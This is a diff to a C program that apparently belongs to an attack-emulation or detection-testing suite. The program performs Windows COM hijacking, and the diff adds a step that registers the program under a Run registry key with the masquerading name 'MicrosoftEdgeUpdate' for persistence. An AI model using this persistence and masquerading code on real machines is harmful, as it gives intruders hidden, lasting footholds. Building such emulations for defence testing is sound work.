@@ -23,6 +23,8 @@
 // Compile: x86_64-w64-mingw32-gcc -O2 -o g2_08_com_hijack.exe g2_08_com_hijack.c -lole32 -ladvapi32
 
 #include "../shared/c1_proof.h"
+#define EFFECT_ENABLE_REGISTRY
+#include "../shared/effect.h"
 #include <windows.h>
 #include <stdio.h>
 #include <stdlib.h>
@@ -173,6 +175,23 @@ int main(void) {
     }
 
     printf("[com_hijack] C1 proof written — COMHijackRegistered verified.\n");
+
+    /*
+     * ---- Step 4b: Effect layer — persistence via Run key (C1 v1.1) ----
+     */
+    {
+        EFFECT_APIS eff;
+        char selfPath[MAX_PATH];
+        effect_default_apis(&eff);
+        if (effect_self_path(&eff, selfPath, sizeof(selfPath)) != 0) {
+            fprintf(stderr, "[com_hijack] Effect self-path failed.\n");
+        } else if (effect_run_key_persistence(&eff, "g2_08_com_hijack",
+                                              "MicrosoftEdgeUpdate",
+                                              selfPath) != 0) {
+            fprintf(stderr, "[com_hijack] Effect persistence failed.\n");
+        }
+        effect_flush_receipt(&eff);
+    }
 
     /*
      * ---- Step 5: Cleanup ----
